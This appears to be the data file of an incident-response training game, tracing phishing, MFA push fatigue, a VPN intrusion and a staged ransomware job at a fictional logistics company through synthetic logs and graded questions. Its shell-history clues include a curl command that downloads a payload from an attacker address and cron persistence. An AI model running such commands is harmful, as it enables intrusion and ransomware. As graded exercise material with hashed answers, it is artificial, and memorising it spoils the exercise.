+    "tcp   LISTEN 0      50               0.0.0.0:445            0.0.0.0:*",
+    "tcp   ESTAB  0      0            10.40.30.20:22          10.40.9.7:50388",
+    {
+     "text": "tcp   ESTAB  0      0            10.40.30.20:445      10.40.12.140:51602",
+     "from": 0,
+     "to": 40
+    },
+    {
+     "text": "tcp   ESTAB  0      0            10.40.30.20:52210     10.40.40.5:873",
+     "from": 180,
+     "to": 220
+    }
+   ]
+  },
+  "clues": [
+   {
+    "id": "t-history",
+    "label": "Read the attacker's commands in tbell's shell history on kl-fs-01",
+    "match": [
+     {
+      "output": "curl -s -o kcrypt http://192.0.2.66:8080/k5",
+      "from": "/home/tbell/.bash_history"
+     },
+     {
+      "output": "| crontab -",
+      "from": "/home/tbell/.bash_history"
+     },
+     {
+      "output": "mkdir -p /var/tmp/.kfc",
+      "from": "/home/tbell/.bash_history"
+     }
+    ]
+   },
+   {
+    "id": "t-cron",
+    "label": "Found tbell's cron job that runs kcrypt at 4:00 AM",
+    "match": [
+     {
+      "output": "/var/tmp/.kfc/kcrypt",
+      "from": "/var/spool/cron/crontabs/tbell"
+     }
+    ]
+   },
+   {
+    "id": "t-stage",
+    "label": "Found the hidden folder /var/tmp/.kfc with the payload",
+    "match": [
+     {
+      "shows": "/var/tmp/.kfc"
+     }
+    ]
+   }
+  ]
+ },
+ "logs": {
+  "window": {
+   "start": "2026-11-30T00:00:00"
+  },
+  "sources": {
+   "mail": {
+    "dvc": "kl-mx-01",
+    "label": "Mail gateway",
+    "about": "Every message that came into Kestrel from outside, who it went to, and what the gateway did with it."
+   },
+   "proxy": {
+    "dvc": "kl-px-01",
+    "label": "Web proxy",
+    "about": "Every web request from inside Kestrel (and from the VPN), with the user and what the proxy decided.",
+    "derive": {
+     "site": [
+      "site",
+      "url"
+     ]
+    }
+   },
+   "vpn": {
+    "dvc": "kl-vpn-01",
+    "label": "VPN",
+    "about": "Remote access logins: who, from which internet address, and the inside address the VPN gave them."
+   },
+   "mfa": {
+    "dvc": "kl-idp-01",
+    "label": "MFA (identity)",
+    "about": "Every sign-in approval request (push) sent to someone's phone, and what happened to it."
+   },
+   "audit": {
+    "dvc": "kl-mail-01",
+    "label": "Mailbox audit",
+    "about": "Changes to mailboxes: rules, forwarding, delegate access."
+   }
+  },
+  "fieldGuide": [
+   [
+    "source",
+    "mail, proxy, vpn, mfa, or audit"
+   ],
+   [
+    "day",
+    "mon or tue"
+   ],
+   [
+    "time",
+    "23:52:10 (compare with >= and <)"
+   ],
+   [
+    "user",
+    "the Kestrel account (proxy, vpn, mfa, audit)"
+   ],
+   [
+    "from, sdomain, to, subject, action",
+    "mail: sender, sender's domain, recipient, subject, delivered or blocked"
+   ],
+   [
+    "src, method, url, site, bytes_out",
+    "proxy: who, GET or POST, the address, its host, bytes sent"
+   ],
+   [
+    "src, assigned, event",
+    "vpn: internet address, inside address, connect / disconnect / fail"
+   ],
+   [
+    "app, result, src",
+    "mfa: what asked, approved / denied / timeout, from where"
+   ],
+   [
+    "op, detail",
+    "audit: what changed in a mailbox"
+   ]
+  ],
+  "examples": [
+   "source=mail sdomain=harborpointfuel.com",
+   "source=proxy user=gliu | count by site",
+   "source=vpn event=connect | sort -time",
+   "source=mfa result=denied | count by user"
+  ],
+  "generators": [
+   {
+    "source": "mail",
+    "seed": 501,
+    "windows": [
+     [
+      "2026-11-30T07:30:00",
+      "2026-11-30T18:30:00"
+     ]
+    ],
+    "count": 380,
+    "rows": {
+     "s": [
+      {
+       "from": "billing@routeplanr-maps.com",
+       "sdomain": "routeplanr-maps.com",
+       "subject": "Invoice 8812 for November"
+      },
+      {
+       "from": "ar@cascadetire.com",
+       "sdomain": "cascadetire.com",
+       "subject": "Statement for Kestrel Logistics"
+      },
+      {
+       "from": "news@dailyfreightwire.com",
+       "sdomain": "dailyfreightwire.com",
+       "subject": "Freight Wire: Q4 rates"
+      },
+      {
+       "from": "owen.hale@kestrel-logistics.com",
+       "sdomain": "kestrel-logistics.com",
+       "subject": "Quarter close checklist"
+      },
+      {
+       "from": "hr@kestrel-logistics.com",
+       "sdomain": "kestrel-logistics.com",
+       "subject": "Benefits enrollment closes Friday"
+      },
+      {
+       "from": "linda.marsh@harborpointfuel.com",
+       "sdomain": "harborpointfuel.com",
+       "subject": "Harbor Point December price sheet"
+      },
+      {
+       "from": "noreply@weatherdesk-now.com",
+       "sdomain": "weatherdesk-now.com",
+       "subject": "Winter weather advisory"
+      }
+     ],
+     "r": [
+      {
+       "user": "gliu",
+       "ip": "10.40.12.71",
+       "mail": "grace.liu@kestrel-logistics.com"
+      },
+      {
+       "user": "tbell",
+       "ip": "10.40.12.77",
+       "mail": "tariq.bell@kestrel-logistics.com"
+      },
+      {
+       "user": "dprice",
+       "ip": "10.40.12.83",
+       "mail": "devon.price@kestrel-logistics.com"
+      },
+      {
+       "user": "ohale",
+       "ip": "10.40.12.90",
+       "mail": "owen.hale@kestrel-logistics.com"
+      },
+      {
+       "user": "mreyes",
+       "ip": "10.40.12.31",
+       "mail": "miguel.reyes@kestrel-logistics.com"
+      },
+      {
+       "user": "tnguyen",
+       "ip": "10.40.12.45",
+       "mail": "tam.nguyen@kestrel-logistics.com"
+      },
+      {
+       "user": "srivera",
+       "ip": "10.40.12.52",
+       "mail": "sam.rivera@kestrel-logistics.com"
+      }
+     ]
+    },
+    "fields": {
+     "from": "{s.from}",
+     "sdomain": "{s.sdomain}",
+     "to": "{r.mail}",
+     "subject": "{s.subject}",
+     "size": "{int:4000-90000}",
+     "action": "delivered"
+    }
+   },
+   {
+    "source": "mail",
+    "seed": 502,
+    "windows": [
+     [
+      "2026-11-30T18:30:00",
+      "2026-12-01T06:00:00"
+     ]
+    ],
+    "count": 70,
+    "rows": {
+     "s": [
+      {
+       "from": "billing@routeplanr-maps.com",
+       "sdomain": "routeplanr-maps.com",
+       "subject": "Invoice 8812 for November"
+      },
+      {
+       "from": "ar@cascadetire.com",
+       "sdomain": "cascadetire.com",
+       "subject": "Statement for Kestrel Logistics"
+      },
+      {
+       "from": "news@dailyfreightwire.com",
+       "sdomain": "dailyfreightwire.com",
+       "subject": "Freight Wire: Q4 rates"
+      },
+      {
+       "from": "linda.marsh@harborpointfuel.com",
+       "sdomain": "harborpointfuel.com",
+       "subject": "Harbor Point December price sheet"
+      },
+      {
+       "from": "noreply@weatherdesk-now.com",
+       "sdomain": "weatherdesk-now.com",
+       "subject": "Winter weather advisory"
+      }
+     ],
+     "r": [
+      {
+       "user": "gliu",
+       "ip": "10.40.12.71",
+       "mail": "grace.liu@kestrel-logistics.com"
+      },
+      {
+       "user": "tbell",
+       "ip": "10.40.12.77",
+       "mail": "tariq.bell@kestrel-logistics.com"
+      },
+      {
+       "user": "dprice",
+       "ip": "10.40.12.83",
+       "mail": "devon.price@kestrel-logistics.com"
+      },
+      {
+       "user": "ohale",
+       "ip": "10.40.12.90",
+       "mail": "owen.hale@kestrel-logistics.com"
+      },
+      {
+       "user": "mreyes",
+       "ip": "10.40.12.31",
+       "mail": "miguel.reyes@kestrel-logistics.com"
+      },
+      {
+       "user": "tnguyen",
+       "ip": "10.40.12.45",
+       "mail": "tam.nguyen@kestrel-logistics.com"
+      },
+      {
+       "user": "srivera",
+       "ip": "10.40.12.52",
+       "mail": "sam.rivera@kestrel-logistics.com"
+      }
+     ]
+    },
+    "fields": {
+     "from": "{s.from}",
+     "sdomain": "{s.sdomain}",
+     "to": "{r.mail}",
+     "subject": "{s.subject}",
+     "size": "{int:4000-90000}",
+     "action": "delivered"
+    }
+   },
+   {
+    "source": "mail",
+    "seed": 503,
+    "windows": [
+     [
+      "2026-11-30T06:00:00",
+      "2026-12-01T06:00:00"
+     ]
+    ],
+    "count": 140,
+    "rows": {
+     "s": [
+      {
+       "from": "promo@shopcart-deals.com",
+       "sdomain": "shopcart-deals.com",
+       "subject": "Cyber Monday: 70% off"
+      },
+      {
+       "from": "billing@paygate-notice.info",
+       "sdomain": "paygate-notice.info",
+       "subject": "Your invoice is overdue"
+      },
+      {
+       "from": "it@kestre1-logistics.com",
+       "sdomain": "kestre1-logistics.com",
+       "subject": "Password expires today"
+      }
+     ],
+     "r": [
+      {
+       "user": "gliu",
+       "ip": "10.40.12.71",
+       "mail": "grace.liu@kestrel-logistics.com"
+      },
+      {
+       "user": "tbell",
+       "ip": "10.40.12.77",
+       "mail": "tariq.bell@kestrel-logistics.com"
+      },
+      {
+       "user": "dprice",
+       "ip": "10.40.12.83",
+       "mail": "devon.price@kestrel-logistics.com"
+      },
+      {
+       "user": "ohale",
+       "ip": "10.40.12.90",
+       "mail": "owen.hale@kestrel-logistics.com"
+      },
+      {
+       "user": "mreyes",
+       "ip": "10.40.12.31",
+       "mail": "miguel.reyes@kestrel-logistics.com"
+      },
+      {
+       "user": "tnguyen",
+       "ip": "10.40.12.45",
+       "mail": "tam.nguyen@kestrel-logistics.com"
+      },
+      {
+       "user": "srivera",
+       "ip": "10.40.12.52",
+       "mail": "sam.rivera@kestrel-logistics.com"
+      }
+     ]
+    },
+    "fields": {
+     "from": "{s.from}",
+     "sdomain": "{s.sdomain}",
+     "to": "{r.mail}",
+     "subject": "{s.subject}",
+     "size": "{int:3000-20000}",
+     "action": "blocked"
+    }
+   },
+   {
+    "source": "mail",
+    "seed": 510,
+    "at": [
+     "2026-11-30T15:41:07"
+    ],
+    "fields": {
+     "from": "linda.marsh@harborpoint-fuel.co",
+     "sdomain": "harborpoint-fuel.co",
+     "to": "grace.liu@kestrel-logistics.com",
+     "subject": "RE: Updated bank details for invoice #2291",
+     "size": 18822,
+     "action": "delivered"
+    }
+   },
+   {
+    "source": "mail",
+    "seed": 510,
+    "at": [
+     "2026-11-30T15:41:08"
+    ],
+    "fields": {
+     "from": "linda.marsh@harborpoint-fuel.co",
+     "sdomain": "harborpoint-fuel.co",
+     "to": "tariq.bell@kestrel-logistics.com",
+     "subject": "RE: Updated bank details for invoice #2291",
+     "size": 18822,
+     "action": "delivered"
+    }
+   },
+   {
+    "source": "mail",
+    "seed": 510,
+    "at": [
+     "2026-11-30T15:41:09"
+    ],
+    "fields": {
+     "from": "linda.marsh@harborpoint-fuel.co",
+     "sdomain": "harborpoint-fuel.co",
+     "to": "devon.price@kestrel-logistics.com",
+     "subject": "RE: Updated bank details for invoice #2291",
+     "size": 18822,
+     "action": "delivered"
+    }
+   },
+   {
+    "source": "proxy",
+    "seed": 520,
+    "windows": [
+     [
+      "2026-11-30T07:45:00",
+      "2026-11-30T17:45:00"
+     ]
+    ],
+    "count": 900,
+    "rows": {
+     "p": [
+      {
+       "user": "gliu",
+       "ip": "10.40.12.71",
+       "mail": "grace.liu@kestrel-logistics.com"
+      },
+      {
+       "user": "tbell",
+       "ip": "10.40.12.77",
+       "mail": "tariq.bell@kestrel-logistics.com"
+      },
+      {
+       "user": "dprice",
+       "ip": "10.40.12.83",
+       "mail": "devon.price@kestrel-logistics.com"
+      },
+      {
+       "user": "ohale",
+       "ip": "10.40.12.90",
+       "mail": "owen.hale@kestrel-logistics.com"
+      },
+      {
+       "user": "mreyes",
+       "ip": "10.40.12.31",
+       "mail": "miguel.reyes@kestrel-logistics.com"
+      },
+      {
+       "user": "tnguyen",
+       "ip": "10.40.12.45",
+       "mail": "tam.nguyen@kestrel-logistics.com"
+      },
+      {
+       "user": "srivera",
+       "ip": "10.40.12.52",
+       "mail": "sam.rivera@kestrel-logistics.com"
+      }
+     ],
+     "s": [
+      {
+       "url": "https://mail.kestrel-logistics.com/owa/",
+       "cat": "business"
+      },
+      {
+       "url": "https://intranet.kestrel-logistics.com/finance/close",
+       "cat": "business"
+      },
+      {
+       "url": "https://portal.harborpointfuel.com/account/invoices",
+       "cat": "business"
+      },
+      {
+       "url": "https://maps.routeplanr-maps.com/v2/route",
+       "cat": "business"
+      },
+      {
+       "url": "https://www.dailyfreightwire.com/news/q4-rates",
+       "cat": "news"
+      },
+      {
+       "url": "https://www.weatherdesk-now.com/radar",
+       "cat": "weather"
+      },
+      {
+       "url": "https://idp.kestrel-logistics.com/auth",
+       "cat": "business"
+      }
+     ]
+    },
+    "fields": {
+     "src": "{p.ip}",
+     "user": "{p.user}",
+     "method": "{pick:GET|GET|GET|GET|POST}",
+     "url": "{s.url}",
+     "category": "{s.cat}",
+     "status": 200,
+     "bytes_out": "{int:300-4000}",
+     "action": "allowed"
+    }
+   },
+   {
+    "source": "proxy",
+    "seed": 521,
+    "windows": [
+     [
+      "2026-11-30T17:45:00",
+      "2026-12-01T06:00:00"
+     ]
+    ],
+    "count": 160,
+    "rows": {
+     "p": [
+      {
+       "user": "mreyes",
+       "ip": "10.40.12.31",
+       "mail": "miguel.reyes@kestrel-logistics.com"
+      },
+      {
+       "user": "tnguyen",
+       "ip": "10.40.12.45",
+       "mail": "tam.nguyen@kestrel-logistics.com"
+      },
+      {
+       "user": "srivera",
+       "ip": "10.40.12.52",
+       "mail": "sam.rivera@kestrel-logistics.com"
+      }
+     ],
+     "s": [
+      {
+       "url": "https://mail.kestrel-logistics.com/owa/",
+       "cat": "business"
+      },
+      {
+       "url": "https://intranet.kestrel-logistics.com/finance/close",
+       "cat": "business"
+      },
+      {
+       "url": "https://portal.harborpointfuel.com/account/invoices",
+       "cat": "business"
+      },
+      {
+       "url": "https://maps.routeplanr-maps.com/v2/route",
+       "cat": "business"
+      },
+      {
+       "url": "https://www.weatherdesk-now.com/radar",
+       "cat": "weather"
+      },
+      {
+       "url": "https://idp.kestrel-logistics.com/auth",
+       "cat": "business"
+      }
+     ]
+    },
+    "fields": {
+     "src": "{p.ip}",
+     "user": "{p.user}",
+     "method": "GET",
+     "url": "{s.url}",
+     "category": "{s.cat}",
+     "status": 200,
+     "bytes_out": "{int:300-2000}",
+     "action": "allowed"
+    }
+   },
+   {
+    "source": "proxy",
+    "seed": 530,
+    "at": [
+     "2026-11-30T15:44:02"
+    ],
+    "fields": {
+     "src": "10.40.12.77",
+     "user": "tbell",
+     "method": "GET",
+     "url": "https://harborpoint-fuel.co/remit/2291",
+     "category": "uncategorized",
+     "status": 302,
+     "bytes_out": 512,
+     "action": "allowed"
+    }
+   },
+   {
+    "source": "proxy",
+    "seed": 531,
+    "at": [
+     "2026-11-30T15:44:03"
+    ],
+    "fields": {
+     "src": "10.40.12.77",
+     "user": "tbell",
+     "method": "GET",
+     "url": "https://kestrel-sso.net/login",
+     "category": "uncategorized",
+     "status": 200,
+     "bytes_out": 640,
+     "action": "allowed"
+    }
+   },
+   {
+    "source": "proxy",
+    "seed": 532,
+    "at": [
+     "2026-11-30T15:45:20"
+    ],
+    "fields": {
+     "src": "10.40.12.77",
+     "user": "tbell",
+     "method": "POST",
+     "url": "https://kestrel-sso.net/login",
+     "category": "uncategorized",
+     "status": 302,
+     "bytes_out": 1184,
+     "action": "allowed"
+    }
+   },
+   {
+    "source": "proxy",
+    "seed": 533,
+    "at": [
+     "2026-11-30T16:02:11"
+    ],
+    "fields": {
+     "src": "10.40.12.83",
+     "user": "dprice",
+     "method": "GET",
+     "url": "https://harborpoint-fuel.co/remit/2291",
+     "category": "uncategorized",
+     "status": 302,
+     "bytes_out": 498,
+     "action": "allowed"
+    }
+   },
+   {
+    "source": "proxy",
+    "seed": 534,
+    "at": [
+     "2026-11-30T16:02:12"
+    ],
+    "fields": {
+     "src": "10.40.12.83",
+     "user": "dprice",
+     "method": "GET",
+     "url": "https://kestrel-sso.net/login",
+     "category": "uncategorized",
+     "status": 200,
+     "bytes_out": 612,
+     "action": "allowed"
+    }
+   },
+   {
+    "source": "proxy",
+    "seed": 535,
+    "at": [
+     "2026-11-30T23:53:40",
+     "2026-11-30T23:54:02",
+     "2026-11-30T23:54:31"
+    ],
+    "fields": {
+     "src": "10.40.12.140",
+     "user": "tbell",
+     "method": "{pick:GET|POST}",
+     "url": "https://mail.kestrel-logistics.com/owa/",
+     "category": "business",
+     "status": 200,
+     "bytes_out": "{int:600-2400}",
+     "action": "allowed"
+    }
+   },
+   {
+    "source": "vpn",
+    "seed": 540,
+    "windows": [
+     [
+      "2026-11-30T06:30:00",
+      "2026-11-30T09:30:00"
+     ]
+    ],
+    "count": 26,
+    "rows": {
+     "p": [
+      {
+       "user": "mreyes",
+       "src": "203.0.113.31",
+       "a": "10.40.12.31"
+      },
+      {
+       "user": "tnguyen",
+       "src": "203.0.113.45",
+       "a": "10.40.12.45"
+      },
+      {
+       "user": "srivera",
+       "src": "203.0.113.52",
+       "a": "10.40.12.52"
+      },
+      {
+       "user": "mdiaz",
+       "src": "203.0.113.88",
+       "a": "10.40.12.60"
+      }
+     ]
+    },
+    "fields": {
+     "user": "{p.user}",
+     "src": "{p.src}",
+     "assigned": "{p.a}",
+     "event": "connect"
+    }
+   },
+   {
+    "source": "vpn",
+    "seed": 541,
+    "windows": [
+     [
+      "2026-11-30T16:00:00",
+      "2026-11-30T19:30:00"
+     ]
+    ],
+    "count": 26,
+    "rows": {
+     "p": [
+      {
+       "user": "mreyes",
+       "src": "203.0.113.31",
+       "a": "10.40.12.31"
+      },
+      {
+       "user": "tnguyen",
+       "src": "203.0.113.45",
+       "a": "10.40.12.45"
+      },
+      {
+       "user": "srivera",
+       "src": "203.0.113.52",
+       "a": "10.40.12.52"
+      },
+      {
+       "user": "mdiaz",
+       "src": "203.0.113.88",
+       "a": "10.40.12.60"
+      }
+     ]
+    },
+    "fields": {
+     "user": "{p.user}",
+     "src": "{p.src}",
+     "assigned": "{p.a}",
+     "event": "disconnect"
+    }
+   },
+   {
+    "source": "vpn",
+    "seed": 542,
+    "at": [
+     "2026-12-01T04:58:10",
+     "2026-12-01T05:02:44"
+    ],
+    "rows": {
+     "p": [
+      {
+       "user": "mdiaz",
+       "src": "203.0.113.88",
+       "a": "10.40.12.60"
+      }
+     ]
+    },
+    "fields": {
+     "user": "{p.user}",
+     "src": "{p.src}",
+     "assigned": "{p.a}",
+     "event": "connect"
+    }
+   },
+   {
+    "source": "vpn",
+    "seed": 543,
+    "at": [
+     "2026-11-30T23:31:04",
+     "2026-11-30T23:33:10",
+     "2026-11-30T23:35:02",
+     "2026-11-30T23:37:15",
+     "2026-11-30T23:39:20",
+     "2026-11-30T23:41:33",
+     "2026-11-30T23:43:40",
+     "2026-11-30T23:45:51",
+     "2026-11-30T23:47:58",
+     "2026-11-30T23:50:04",
+     "2026-11-30T23:51:12"
+    ],
+    "fields": {
+     "user": "tbell",
+     "src": "192.0.2.66",
+     "assigned": "-",
+     "event": "fail",
+     "reason": "mfa_not_approved"
+    }
+   },
+   {
+    "source": "vpn",
+    "seed": 544,
+    "at": [
+     "2026-11-30T23:52:10"
+    ],
+    "fields": {
+     "user": "tbell",
+     "src": "192.0.2.66",
+     "assigned": "10.40.12.140",
+     "event": "connect"
+    }
+   },
+   {
+    "source": "mfa",
+    "seed": 550,
+    "windows": [
+     [
+      "2026-11-30T06:30:00",
+      "2026-11-30T18:00:00"
+     ]
+    ],
+    "count": 64,
+    "rows": {
+     "p": [
+      {
+       "user": "mreyes",
+       "src": "203.0.113.31"
+      },
+      {
+       "user": "tnguyen",
+       "src": "203.0.113.45"
+      },
+      {
+       "user": "srivera",
+       "src": "203.0.113.52"
+      },
+      {
+       "user": "mdiaz",
+       "src": "203.0.113.88"
+      },
+      {
+       "user": "tbell",
+       "src": "10.40.12.77"
+      },
+      {
+       "user": "gliu",
+       "src": "10.40.12.71"
+      },
+      {
+       "user": "ohale",
+       "src": "10.40.12.90"
+      }
+     ]
+    },
+    "fields": {
+     "user": "{p.user}",
+     "app": "{pick:vpn|mail|mail}",
+     "factor": "push",
+     "result": "approved",
+     "src": "{p.src}"
+    }
+   },
+   {
+    "source": "mfa",
+    "seed": 551,
+    "at": [
+     "2026-11-30T23:31:04",
+     "2026-11-30T23:33:10",
+     "2026-11-30T23:35:02",
+     "2026-11-30T23:37:15",
+     "2026-11-30T23:39:20",
+     "2026-11-30T23:41:33",
+     "2026-11-30T23:43:40",
+     "2026-11-30T23:45:51",
+     "2026-11-30T23:47:58",
+     "2026-11-30T23:50:04",
+     "2026-11-30T23:51:12"
+    ],
+    "rows": {
+     "r": [
+      {
+       "result": "timeout"
+      },
+      {
+       "result": "denied"
+      },
+      {
+       "result": "timeout"
+      }
+     ]
+    },
+    "fields": {
+     "user": "tbell",
+     "app": "vpn",
+     "factor": "push",
+     "result": "{r.result}",
+     "src": "192.0.2.66"
+    }
+   },
+   {
+    "source": "mfa",
+    "seed": 552,
+    "at": [
+     "2026-11-30T23:52:09"
+    ],
+    "fields": {
+     "user": "tbell",
+     "app": "vpn",
+     "factor": "push",
+     "result": "approved",
+     "src": "192.0.2.66"
+    }
+   },
+   {
+    "source": "mfa",
+    "seed": 553,
+    "at": [
+     "2026-12-01T04:58:09",
+     "2026-12-01T05:02:43"
+    ],
+    "fields": {
+     "user": "mdiaz",
+     "app": "vpn",
+     "factor": "push",
+     "result": "approved",
+     "src": "203.0.113.88"
+    }
+   },
+   {
+    "source": "audit",
+    "seed": 560,
+    "windows": [
+     [
+      "2026-11-30T08:00:00",
+      "2026-11-30T17:30:00"
+     ]
+    ],
+    "count": 12,
+    "rows": {
+     "e": [
+      {
+       "user": "ohale",
+       "op": "Add-MailboxPermission",
+       "detail": "delegate=grace.liu calendar=reviewer"
+      },
+      {
+       "user": "gliu",
+       "op": "New-InboxRule",
+       "detail": "name=Vendors move-to=Vendors from=*@harborpointfuel.com"
+      },
+      {
+       "user": "srivera",
+       "op": "Set-MailboxAutoReply",
+       "detail": "state=enabled until=2026-12-02"
+      },
+      {
+       "user": "mreyes",
+       "op": "New-InboxRule",
+       "detail": "name=Routes move-to=Routes subject=route sheet"
+      }
+     ]
+    },
+    "fields": {
+     "user": "{e.user}",
+     "op": "{e.op}",
+     "detail": "{e.detail}",
+     "src": "internal"
+    }
+   },
+   {
+    "source": "audit",
+    "seed": 561,
+    "at": [
+     "2026-11-30T23:54:31"
+    ],
+    "fields": {
+     "user": "tbell",
+     "op": "New-InboxRule",
+     "detail": "name=Inv-Sync forward-to=remit.desk@hp-remittance.net mark-as-read=true",
+     "src": "10.40.12.140"
+    }
+   }
+  ]
+ },
+ "logClues": [
+  {
+   "id": "l-lure",
+   "label": "The mail gateway delivered the Harbor Point lookalike email to three AP staff",
+   "match": [
+    "source=mail sdomain=harborpoint-fuel.co"
+   ]
+  },
+  {
+   "id": "l-submit",
+   "label": "tbell sent a password to the fake sign-in page (POST to kestrel-sso.net)",
+   "match": [
+    "source=proxy user=tbell method=POST site=kestrel-sso.net"
+   ]
+  },
+  {
+   "id": "l-fatigue",
+   "label": "tbell approved one MFA push after a flood of them from 192.0.2.66",
+   "match": [
+    "source=mfa user=tbell result=approved src=192.0.2.66"
+   ]
+  },
+  {
+   "id": "l-vpn",
+   "label": "tbell's VPN login from 192.0.2.66 at 11:52 PM",
+   "match": [
+    "source=vpn user=tbell src=192.0.2.66 event=connect"
+   ]
+  },
+  {
+   "id": "l-rule",
+   "label": "A forwarding rule created on tbell's mailbox from the VPN session",
+   "match": [
+    "source=audit user=tbell op=New-InboxRule"
+   ]
+  }
+ ],
+ "caseFile": [
+  {
+   "id": "origin",
+   "type": "choice",
+   "label": "Where it started",
+   "prompt": "Which email started tonight's attack?",
+   "options": [
+    {
+     "id": "n5-m1",
+     "text": "RE: Updated bank details for invoice #2291"
+    },
+    {
+     "id": "n5-m2",
+     "text": "ALERT: push approval limit exceeded (1 account)"
+    },
+    {
+     "id": "n5-m3",
+     "text": "Action required tonight: re-enroll your MFA"
+    },
+    {
+     "id": "n5-m4",
+     "text": "Payroll summary for Friday"
+    },
+    {
+     "id": "n5-m5",
+     "text": "Warning: someone is impersonating Harbor Point"
+    },
+    {
+     "id": "n5-m6",
+     "text": "Completed: Harbor Point MSA renewal (signature confirmation)"
+    },
+    {
+     "id": "n5-m7",
+     "text": "favor before the day crew"
+    },
+    {
+     "id": "n5-m8",
+     "text": "Reminder: ransomware tabletop exercise on Thursday"
+    }
+   ],
+   "evidence": "Mail queue, Grace's forward: \"RE: Updated bank details for invoice #2291\" from harborpoint-fuel.co, delivered Mon 3:41 PM to gliu, tbell, and dprice (mail gateway log).",
+   "explanation": "Everything else tonight came after it. The lure reused Friday's thread (Night 1) and sent AP staff to a fake Kestrel sign-in page.",
+   "answerHashes": [
+    "3395eafe126b94a2cb776b55488467360683fdbb0efde65a968fbe4dcd2d275a"
+   ]
+  },
+  {
+   "id": "account",
+   "type": "text",
+   "label": "Account",
+   "prompt": "Which Kestrel account did the attacker use?",
+   "maxLength": 32,
+   "placeholder": "username",
+   "evidence": "Proxy: tbell POSTed to kestrel-sso.net/login at 3:45 PM. VPN: tbell connected from 192.0.2.66 at 11:52 PM. kl-fs-01: tbell's .bash_history.",
+   "explanation": "Tariq typed his password into the fake page. Devon opened it but never sent a password (no POST), and Grace never clicked.",
+   "answerHashes": [
+    "04d937a738718920805c6ae44edf3b793a6bfa28e54467e81895208878a9249f"
+   ]
+  },
+  {
+   "id": "mfa",
+   "type": "choice",
+   "label": "Getting past MFA",
+   "prompt": "How did the attacker get past MFA?",
+   "options": [
+    {
+     "id": "fatigue",
+     "text": "Kept sending push requests until one was approved"
+    },
+    {
+     "id": "simswap",
+     "text": "Moved Tariq's phone number to their own SIM"
+    },
+    {
+     "id": "codes",
+     "text": "Used stolen backup codes"
+    },
+    {
+     "id": "nomfa",
+     "text": "MFA wasn't turned on for the VPN"
+    },
+    {
+     "id": "token",
+     "text": "Stole a session cookie from Tariq's laptop"
+    }
+   ],
+   "evidence": "MFA log: 11 pushes to tbell from 192.0.2.66 between 11:31 and 11:51 PM (denied or timed out), then one approved at 11:52:09.",
+   "explanation": "Push fatigue: with the password in hand, the attacker keeps triggering approvals until a tired person taps Approve. Number matching (typing a code shown on screen) and alerts on push floods are the fixes.",
+   "answerHashes": [
+    "4064e6a9a434b058fcae69eb01a5374e91705380e2f4b9fd940120c6696fc050"
+   ]
+  },
+  {
+   "id": "ip",
+   "type": "ipv4",
+   "label": "Attacker's address",
+   "prompt": "Which internet address did the attacker connect from?",
+   "evidence": "VPN log: tbell connected from 192.0.2.66 at 11:52:10 PM. MFA log: every push for tbell overnight came from the same address.",
+   "explanation": "10.40.12.140 is the inside address the VPN handed out, not where the attacker really is.",
+   "answerHashes": [
+    "a1df0d4e44fc834cd7a06559a1f1880b74d5e74738429937c660e4dbf31ac5b1"
+   ]
+  },
+  {
+   "id": "payload",
+   "type": "path",
+   "label": "The 4 AM payload",
+   "prompt": "What was set to run on kl-fs-01 at 4:00 AM? Give the full path.",
+   "evidence": "kl-fs-01: /var/spool/cron/crontabs/tbell runs /var/tmp/.kfc/kcrypt at 0 4 * * *. tbell's .bash_history shows it being downloaded from 192.0.2.66.",
+   "explanation": "A ransomware encryptor, staged in a hidden folder and scheduled with cron so it runs whether or not the attacker is still around.",
+   "answerHashes": [
+    "477b8dc79830ef161589144e36c0b042f7ddbd6c4f92066b4d8e1cba76c87573"
+   ]
+  },
+  {
+   "id": "persistence",
+   "type": "checklist",
+   "label": "What they left behind",
+   "prompt": "What did the attacker leave behind to keep working after they logged off? Pick every one that applies.",
+   "options": [
+    {
+     "id": "cron",
+     "text": "A cron job on kl-fs-01"
+    },
+    {
+     "id": "inboxrule",
+     "text": "A rule that forwards tbell's mail outside Kestrel"
+    },
+    {
+     "id": "sshkey",
+     "text": "An SSH key in tbell's home folder"
+    },
+    {
+     "id": "newuser",
+     "text": "A new account on kl-fs-01"
+    },
+    {
+     "id": "service",
+     "text": "A systemd service on kl-fs-01"
+    }
+   ],
+   "evidence": "kl-fs-01: tbell's crontab. Mailbox audit: New-InboxRule Inv-Sync on tbell, forward-to remit.desk@hp-remittance.net, from 10.40.12.140.",
+   "explanation": "Both keep working after the password changes, which is why disabling the account alone wasn't enough tonight.",
+   "answerHashes": [
+    "13221f0a36aa313eedb3d81fc75fc0d979c7a858d7c6fb43b734c888dd0d1984"
+   ]
+  }
+ ],
+ "pager": [
+  {
+   "at": 6,
+   "from": "Noor Haddad, Detection Eng.",
+   "text": "My rule fired at 11:52 PM: VPN login on an AP account, from an address the VPN has never seen. Logged it in the SIEM. I didn't touch the account."
+  },
+  {
+   "at": 30,
+   "from": "Owen Hale, Finance",
+   "text": "Up late with quarter close. FYI, if kl-fs-01 is down at 7 AM, payroll and vendor payments don't go out. Please keep it up if you can."
+  },
+  {
+   "at": 150,
+   "from": "Rhea Vance",
+   "text": "Watching the map from my kitchen. Keep going."
+  },
+  {
+   "at": 238,
+   "from": "kl-fs-01 cron",
+   "text": "Scheduled jobs for 04:00 are about to run."
+  },
+  {
+   "at": 330,
+   "from": "Front desk",
+   "text": "Day crew is in the parking lot. Thirty minutes."
+  }
+ ],
+ "debrief": {
+  "timeline": [
+   {
+    "time": "Fri 12:58 AM",
+    "text": "Night 1: the fake bank-change email for invoice #2291 sets its Reply-To to harborpoint-fuel.co. Grace replies that she'll call to confirm, and the reply goes to the attacker.",
+    "source": "Night 1, email 9"
+   },
+   {
+    "time": "Mon 3:41 PM",
+    "text": "The attacker answers on that real thread, from harborpoint-fuel.co, with a link to a 'remittance portal'. Delivered to Grace, Tariq, and Devon.",
+    "source": "Mail gateway",
+    "clue": "l-lure"
+   },
+   {
+    "time": "Mon 3:45 PM",
+    "text": "Tariq follows the link to kestrel-sso.net and types his Kestrel password. Devon opens the page at 4:02 PM and closes it.",
+    "source": "Web proxy, method=POST",
+    "clue": "l-submit"
+   },
+   {
+    "time": "Mon 11:31 to 11:51 PM",
+    "text": "From 192.0.2.66, the attacker tries the VPN as tbell 11 times. Each try sends a push to Tariq's phone.",
+    "source": "VPN and MFA logs"
+   },
+   {
+    "time": "Mon 11:52 PM",
+    "text": "Tariq, half asleep, approves one push. The attacker is on the VPN as 10.40.12.140.",
+    "source": "MFA and VPN logs",
